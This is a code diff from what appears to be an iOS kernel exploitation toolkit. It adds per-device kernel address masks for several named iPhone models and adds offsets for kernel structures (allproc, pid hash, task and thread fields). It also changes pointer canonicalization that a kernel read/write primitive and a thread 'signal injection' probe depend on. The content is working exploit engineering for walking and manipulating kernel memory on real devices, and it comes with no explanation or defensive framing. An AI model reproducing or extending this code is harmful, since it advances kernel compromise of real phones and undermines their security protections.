@@ -19,6 +19,17 @@
 #import <sys/ucontext.h>
 #import <unistd.h>
 
+/* Runtime overrides shared with Cyanide's canonical RemoteCall offset table.
+ * They remain zero for the statically profiled iPhone17,3 target unless a
+ * later probe supplies a stronger value. */
+uint64_t TerminusResolvedAllproc;
+uint64_t TerminusResolvedPidHashDescriptor;
+uint64_t TerminusResolvedPlatformTaskPolicy;
+uint32_t TerminusResolvedProcTaskOffset;
+uint32_t TerminusResolvedThreadTROOffset;
+uint32_t TerminusResolvedThreadROTaskOffset;
+uint32_t TerminusResolvedTaskSharedSlideOffset;
+
 /* Deprecated from the public SDK, but still exported by libSystem on the
  * exact target and used here only by the app-owned transition proof. */
 extern int getcontext(ucontext_t *);
@@ -76,6 +87,28 @@ static const uint64_t kDuoVAMask = 0x3ffffffffffULL;
 static const uint64_t kDuoVASign = 0x20000000000ULL;
 static const uint64_t kDuoTagMask = 0x0f00000000000000ULL;
 static const uint64_t kDuoUserVAMask = 0x7fffffffffULL;
+
+/* Cyanide's iPhone 16 / H17 target uses the older 39-bit kernel VA window.
+ * The generic x1 table uses a 42-bit window, so pointer normalization must
+ * follow the selected RemoteCall target rather than a single global mask. */
+static BOOL RCIsOldKernelVALayout(void) {
+    KRWDuoRemoteCallTarget target = KRWDuoRemoteCallCurrentTarget();
+    return target == KRWDuoRemoteCallTarget24A446H18Phone16 ||
+        target == KRWDuoRemoteCallTarget24A446H17Phone17_5 ||
+        target == KRWDuoRemoteCallTarget24A446H17Phone17_1 ||
+        target == KRWDuoRemoteCallTarget24A446H18Phone14 ||
+        target == KRWDuoRemoteCallTarget24A446Phone15 ||
+        target == KRWDuoRemoteCallTarget24A446Phone14Pro ||
+        target == KRWDuoRemoteCallTarget24B156A13;
+}
+
+static uint64_t RCVAMask(void) {
+    return RCIsOldKernelVALayout() ? kDuoUserVAMask : kDuoVAMask;
+}
+
+static uint64_t RCVASign(void) {
+    return RCIsOldKernelVALayout() ? 0x4000000000ULL : kDuoVASign;
+}
 
 enum {
     RCASTGuard = 0x1000,
@@ -603,8 +636,9 @@ static BOOL RCQuiesceTransport(uint32_t timeoutMs, krw_log_block_t logger,
 }
 
 static uint64_t RCCanonicalize(uint64_t value) {
-    value &= kDuoVAMask;
-    if (value & kDuoVASign) value |= ~kDuoVAMask;
+    uint64_t mask = RCVAMask();
+    value &= mask;
+    if (value & RCVASign()) value |= ~mask;
     return value;
 }
 
@@ -612,20 +646,23 @@ static BOOL RCIsKernelPointer(uint64_t value) {
     uint64_t normalized = value | kDuoTagMask;
     return value != 0 &&
         (normalized & 0xfffffc0000000000ULL) == 0xfffffc0000000000ULL &&
-        (value & kDuoVASign) != 0;
+        (value & RCVASign()) != 0;
 }
 
 static uint64_t RCPointerForAccess(uint64_t raw) {
-    if (RCIsKernelPointer(raw)) return raw;
+    if (!raw) return 0;
     uint64_t canonical = RCCanonicalize(raw);
+    if (!RCIsKernelPointer(canonical)) return 0;
     return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
 }
 
 static uint64_t RCDecodeSMRPointer(uint64_t raw) {
-    uint64_t value = raw & kDuoVAMask;
-    if ((value & kDuoVASign) == 0) {
+    uint64_t mask = RCVAMask();
+    uint64_t sign = RCVASign();
+    uint64_t value = raw & mask;
+    if ((value & sign) == 0) {
         if (!value) return 0;
-        value = (value & ~0x3fffULL & ~kDuoVASign) | kDuoVASign;
+        value = (value & ~0x3fffULL & ~sign) | sign;
     } else {
         value &= ~0x1fULL;
     }
@@ -1732,8 +1769,8 @@ BOOL krw_duo_signal_injection_probe(krw_log_block_t logger, NSError **error) {
         !RCReadPointer(selfProc + RCProcUthreadList, &firstUthread,
                        &operationError, @"self first uthread")) goto cleanup;
 
-    uint64_t firstThreadVA = firstThread & kDuoVAMask;
-    uint64_t firstUthreadVA = firstUthread & kDuoVAMask;
+    uint64_t firstThreadVA = firstThread & RCVAMask();
+    uint64_t firstUthreadVA = firstUthread & RCVAMask();
     if (firstUthreadVA <= firstThreadVA) {
         operationError = RCError(134,
             @"uthread list did not follow the task's first thread");
@@ -1759,13 +1796,13 @@ BOOL krw_duo_signal_injection_probe(krw_log_block_t logger, NSError **error) {
                                    &operationError,
                                    @"first tagged uthread")) goto cleanup;
 
-    uint64_t listHeadVA = (selfProc + RCProcUthreadList) & kDuoVAMask;
+    uint64_t listHeadVA = (selfProc + RCProcUthreadList) & RCVAMask();
     uint32_t listOffset = UINT32_MAX;
     unsigned listCandidates = 0;
     for (uint32_t offset = 8; offset + 8 <= uthreadSize; offset += 8) {
         uint64_t raw = 0;
         memcpy(&raw, firstSnapshot + offset, sizeof(raw));
-        if ((raw & kDuoVAMask) == listHeadVA) {
+        if ((raw & RCVAMask()) == listHeadVA) {
             listOffset = offset - 8;
             ++listCandidates;
         }
@@ -1777,11 +1814,11 @@ BOOL krw_duo_signal_injection_probe(krw_log_block_t logger, NSError **error) {
         goto cleanup;
     }
 
-    uint64_t helperThreadVA = helperThread & kDuoVAMask;
+    uint64_t helperThreadVA = helperThread & RCVAMask();
     uint64_t currentUthread = firstUthread;
     unsigned traversed = 0;
     for (; traversed < 128 && currentUthread; ++traversed) {
-        uint64_t currentVA = currentUthread & kDuoVAMask;
+        uint64_t currentVA = currentUthread & RCVAMask();
         if (currentVA == helperThreadVA + threadSize) {
             helperUthread = currentUthread;
             break;
